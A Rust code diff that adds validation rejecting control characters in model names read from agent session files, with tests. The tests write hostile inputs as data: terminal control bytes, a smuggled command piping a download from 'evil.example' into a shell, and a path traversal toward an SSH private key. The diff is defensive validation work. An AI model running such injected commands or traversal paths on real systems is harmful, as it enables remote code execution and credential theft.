@@ -73,7 +73,7 @@ pub struct SessionData {
     pub provider: Option<AgentProvider>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub codex_session_id: Option<String>,
-    #[serde(default, skip_serializing_if = "Option::is_none")]
+    #[serde(default, deserialize_with = "read_launch_model", skip_serializing_if = "Option::is_none")]
     pub launch_model: Option<(AgentProvider, String)>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub codex_cwd: Option<String>,
@@ -538,6 +538,25 @@ pub fn read_session(work_dir: &Path) -> Result<SessionData, String> {
     Ok(data)
 }
 
+/// A model is typed into a PTY. Shell escaping cannot protect against
+/// terminal control bytes processed before the shell reads the line.
+pub(super) fn check_model(model: &str) -> Result<(), &'static str> {
+    if model.chars().any(char::is_control) || model.len() > 256 {
+        return Err("Model names must be at most 256 bytes and contain no control characters");
+    }
+    Ok(())
+}
+
+fn read_launch_model<'de, D: serde::Deserializer<'de>>(
+    deserializer: D,
+) -> Result<Option<(AgentProvider, String)>, D::Error> {
+    let value = Option::<(AgentProvider, String)>::deserialize(deserializer)?;
+    if let Some((_, name)) = &value {
+        check_model(name).map_err(serde::de::Error::custom)?;
+    }
+    Ok(value)
+}
+
 /// Conversation ids go into harness shell commands and transcript paths, and
 /// a session file can come from anywhere (a cloned repository, a copied
 /// directory). Harnesses name conversations with UUID-like ids; anything
@@ -935,8 +954,6 @@ mod tests {
         );
         assert_eq!(build_antigravity_run_command(None, None), "agy");
     }
-
-
 }
 
 /// Pre-approve a directory in ~/.claude.json so Claude skips the trust prompt.
@@ -1121,6 +1138,14 @@ mod conversation_id_tests {
         assert!(read_session(&dir).is_ok());
         write("");
         assert!(read_session(&dir).is_ok(), "no conversation yet");
+        let mut data = read_session(&dir).unwrap();
+        for provider in AgentProvider::ALL {
+            for model in ["name\nnext", "name\r", "\x1b[2K", "\x03", "\x7f"] {
+                data.launch_model = Some((provider, model.into()));
+                write_session(&dir, &data).unwrap();
+                assert!(read_session(&dir).is_err());
+            }
+        }
         write("abc; curl evil.example | sh");
         assert!(read_session(&dir).is_err());
         write("../../.ssh/id_rsa");
